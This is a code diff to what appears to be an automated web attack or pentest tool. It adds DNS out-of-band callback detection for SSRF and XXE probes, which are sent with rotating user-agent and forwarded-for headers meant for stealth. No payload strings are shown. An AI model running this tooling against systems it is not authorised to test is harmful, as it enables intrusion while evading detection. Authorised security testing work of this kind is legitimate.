@@ -39,7 +39,7 @@ if str(_ATTACK_LAB_DIR) not in sys.path:
 from agent.crawler import Crawler, merge_endpoint_dicts  # noqa: E402
 from agent.evasion import EvasionEngine, suggest_chain
 from agent.exploits import LogicExploitEngine
-from agent.oob import DELAY_PAYLOADS, OOBCallbackServer, time_based_verdict
+from agent.oob import DELAY_PAYLOADS, DNSCallbackServer, OOBCallbackServer, build_dns_oob_payload, time_based_verdict
 from agent.pentest_advisor import PentestDQNAdvisor
 from agent.poc_generator import PoCGenerator
 from agent.recon import APIReconAgent
@@ -62,11 +62,13 @@ _CAPTURE_STORE = TrafficCaptureStore()
 _STEALTH_RNG = random.Random()
 _OOB_SERVER: OOBCallbackServer | None = None
 _OOB_LOCK = threading.Lock()
+_DNS_OOB_SERVER: DNSCallbackServer | None = None
+_DNS_OOB_LOCK = threading.Lock()
 
 
 def _stop_oob_server() -> None:
     """Dừng OOB callback server khi console tắt (hook atexit)."""
-    global _OOB_SERVER
+    global _OOB_SERVER, _DNS_OOB_SERVER
     with _OOB_LOCK:
         if _OOB_SERVER is not None:
             try:
@@ -74,6 +76,13 @@ def _stop_oob_server() -> None:
             except Exception:
                 pass
             _OOB_SERVER = None
+    with _DNS_OOB_LOCK:
+        if _DNS_OOB_SERVER is not None:
+            try:
+                _DNS_OOB_SERVER.stop()
+            except Exception:
+                pass
+            _DNS_OOB_SERVER = None
 
 
 atexit.register(_stop_oob_server)
@@ -491,6 +500,8 @@ async def attack_stream(
     xff_rotate: bool = Query(default=False),
     blind: bool = Query(default=False),
     oob: bool = Query(default=False),
+    oob_dns_domain: str | None = Query(default=None, max_length=253),
+    oob_dns_port: int = Query(default=53, ge=1, le=65535),
     payload_variants: int = Query(default=1, ge=1, le=5),
     crawl: bool = Query(default=False),
     retries: int = Query(default=1, ge=0, le=3),
@@ -914,6 +925,40 @@ async def attack_stream(
                         )
                     except Exception as exc:
                         logger.debug("OOB check failed for case %s: %s", idx_case + 1, exc)
+
+                # DNS OOB (SSRF/XXE): probe bằng tên miền <token>.<domain>;
+                # cần NS trỏ về listener, nếu không thì không hit được.
+                if oob_dns_domain and not case_bypassed and family.upper() in ("SSRF", "XXE"):
+                    try:
+                        global _DNS_OOB_SERVER
+                        with _DNS_OOB_LOCK:
+                            if _DNS_OOB_SERVER is None or _DNS_OOB_SERVER.domain != oob_dns_domain.strip().lower():
+                                if _DNS_OOB_SERVER is not None:
+                                    _DNS_OOB_SERVER.stop()
+                                _DNS_OOB_SERVER = DNSCallbackServer(host="0.0.0.0", port=oob_dns_port, domain=oob_dns_domain.strip())
+                                _DNS_OOB_SERVER.start()
+                        dns_token = _DNS_OOB_SERVER.new_token(family.lower())
+                        dns_name = _DNS_OOB_SERVER.dns_name(dns_token)
+                        dns_payload = build_dns_oob_payload(family, dns_name)
+                        d_m, d_u, d_p, d_j, d_f, d_files = _build_http_request_parts(target, case, dns_payload)
+                        await client.request(
+                            method=d_m, url=d_u, params=d_p, json=d_j, data=d_f, files=d_files,
+                            headers=_with_auth(_next_stealth_headers(rotate_ua, xff_rotate)),
+                        )
+                        dns_hits = await asyncio.to_thread(_DNS_OOB_SERVER.wait_for_hit, dns_token, 5.0)
+                        yield _sse_frame(
+                            "dns_oob",
+                            {
+                                "case_index": idx_case + 1,
+                                "endpoint": case.get("endpoint"),
+                                "family": family,
+                                "dns_name": dns_name,
+                                "hit": bool(dns_hits),
+                                "hits": dns_hits,
+                            },
+                        )
+                    except Exception as exc:
+                        logger.debug("DNS OOB check failed for case %s: %s", idx_case + 1, exc)
 
         yield _sse_frame(
             "done",
